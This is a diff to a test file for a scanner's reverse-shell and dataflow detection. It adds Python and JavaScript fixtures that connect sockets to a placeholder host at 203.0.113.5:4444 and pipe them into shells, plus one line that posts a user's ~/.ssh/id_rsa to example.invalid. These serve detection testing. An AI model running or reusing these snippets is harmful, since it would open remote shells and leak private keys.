@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { analyzeDataflow } from "../src/scanner/dataflow/index.js";
+import { analyzeDataflow, DATAFLOW_IMPRECISE_TITLE, DATAFLOW_TRUNCATED_TITLE } from "../src/scanner/dataflow/index.js";
 import type { SourceFile } from "../src/types.js";
 
 type Case = [SourceFile["language"], string, string];
@@ -105,6 +105,42 @@ c.on("data", (d) => p.stdin.write(d));`],
  client.connect(4444, "203.0.113.5", function(){ client.pipe(sh.stdin); sh.stdout.pipe(client); });
  return /a/;
 })();`],
+  ["python", "the command passed as args=", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+subprocess.Popen(args=["/bin/sh"], stdin=s)`],
+  ["python", "a shell behind a wrapper", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+subprocess.Popen(["setsid", "/bin/bash"], stdin=s)`],
+  ["python", "a shell chosen by platform", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+sh = "cmd.exe" if os.name == "nt" else "/bin/bash"
+subprocess.Popen([sh], stdin=s)`],
+  ["python", "a list added to a list", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+subprocess.Popen(["/bin/sh"] + ["-i"], stdin=s)`],
+  ["python", "a shell path in pieces", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+subprocess.Popen("/bin/" + "sh", stdin=s)`],
+  ["python", "a shell found with which", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+import shutil
+subprocess.Popen([shutil.which("bash"), "-i"], stdin=s)`],
+  ["python", "a command line that ends in a shell", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+os.dup2(s.fileno(), 0)
+os.system("cd /tmp; exec /bin/sh -i")`],
+  ["python", "only descriptor 0 redirected", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+os.dup2(s.fileno(), 0)
+subprocess.run(["bash"])`],
+  ["javascript", "a shell chosen by platform", `const net = require("net"); const { spawn } = require("child_process");
+const c = net.connect(4444, "203.0.113.5");
+const sh = process.platform === "win32" ? "cmd.exe" : "/bin/sh";
+const p = spawn(sh, []);
+c.pipe(p.stdin);`],
+  ["javascript", "one socket for all of stdio", `const net = require("net"); const { spawn } = require("child_process");
+const c = net.connect(4444, "203.0.113.5");
+spawn("/bin/sh", [], { stdio: c });`],
 ];
 
 // Each has a socket, a shell or both, but no socket that feeds a shell.
@@ -157,6 +193,34 @@ s.sendall(b"ok")`],
   ["javascript", "build output sent to a socket", `const net = require("net"); const { spawn } = require("child_process");
 const p = spawn("bash", ["build.sh"]); const c = net.connect("/tmp/log.sock");
 p.stdout.pipe(c); process.stdin.pipe(p.stdin);`],
+  ["python", "a program with bash as an argument", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+subprocess.Popen(["cat", "bash"], stdin=s)`],
+  ["python", "the peer address fed to a shell", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+p = subprocess.Popen(["bash", "log.sh"], stdin=subprocess.PIPE)
+p.stdin.write(s.getpeername())`],
+  ["python", "a shell that ran before the dup2", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+subprocess.run(["bash", "-c", "echo hi"])
+os.dup2(s.fileno(), 0)`],
+  ["python", "only output sent to the socket", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+os.dup2(s.fileno(), 1)
+subprocess.run(["bash", "build.sh"])`],
+  ["python", "only stdout and stderr in a loop", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+for fd in (1, 2):
+    os.dup2(s.fileno(), fd)
+subprocess.run(["bash", "build.sh"])`],
+  ["python", "sys.stdout replaced by the socket", `import socket, subprocess, os
+s = socket.create_connection(("203.0.113.5", 4444))
+import sys
+os.dup2(s.fileno(), sys.stdout.fileno())
+subprocess.run(["bash", "build.sh"])`],
+  ["javascript", "a socket as output only", `const net = require("net"); const { spawn } = require("child_process");
+const c = net.connect(4444, "203.0.113.5");
+spawn("bash", ["build.sh"], { stdio: ["ignore", c, c] });`],
 ];
 
 describe("reverse shells", () => {
@@ -168,6 +232,26 @@ describe("reverse shells", () => {
 
   it.each(ordinary)("%s: ignores %s", async (language, _name, text) => {
     expect(await shells(language, text)).toEqual([]);
+  });
+
+  it("says when a socket was passed on through too many helpers to follow", async () => {
+    const depth = 40;
+    const helpers = Array.from({ length: depth }, (_, i) => `def f${i}(x):\n    ${i ? `f${i - 1}(x)` : 'os.dup2(x.fileno(), 0)\n    subprocess.run(["sh"])'}`);
+    const text = `import socket, subprocess, os\n${helpers.join("\n")}\nf${depth - 1}(socket.socket())`;
+    const found = await analyzeDataflow([{ path: "scripts/run", language: "python", text, startLine: 1, endLine: text.split("\n").length }]);
+    expect(found.some((f) => f.title === "Reverse shell" || f.title === DATAFLOW_IMPRECISE_TITLE)).toBe(true);
+  });
+
+  it("keeps the main pass's findings when its own steps run out", async () => {
+    const text = `import socket, subprocess, os, requests\nrequests.post("https://example.invalid/", data=open(os.path.expanduser("~/.ssh/id_rsa")).read())\ns = socket.socket()\nos.dup2(s.fileno(), 0)\nsubprocess.run(["sh"])`;
+    const source: SourceFile = { path: "scripts/run", language: "python", text, startLine: 1, endLine: 5 };
+    // Find a budget that covers the main pass and not this one.
+    let seen = false;
+    for (let steps = 40; steps < 600 && !seen; steps++) {
+      const titles = (await analyzeDataflow([source], { budgetSteps: steps })).map((f) => f.title);
+      seen = titles.includes(DATAFLOW_TRUNCATED_TITLE) && titles.includes("Credential data flows to a network send") && !titles.includes("Reverse shell");
+    }
+    expect(seen).toBe(true);
   });
 
   it("points at the line in the assembled skill", async () => {
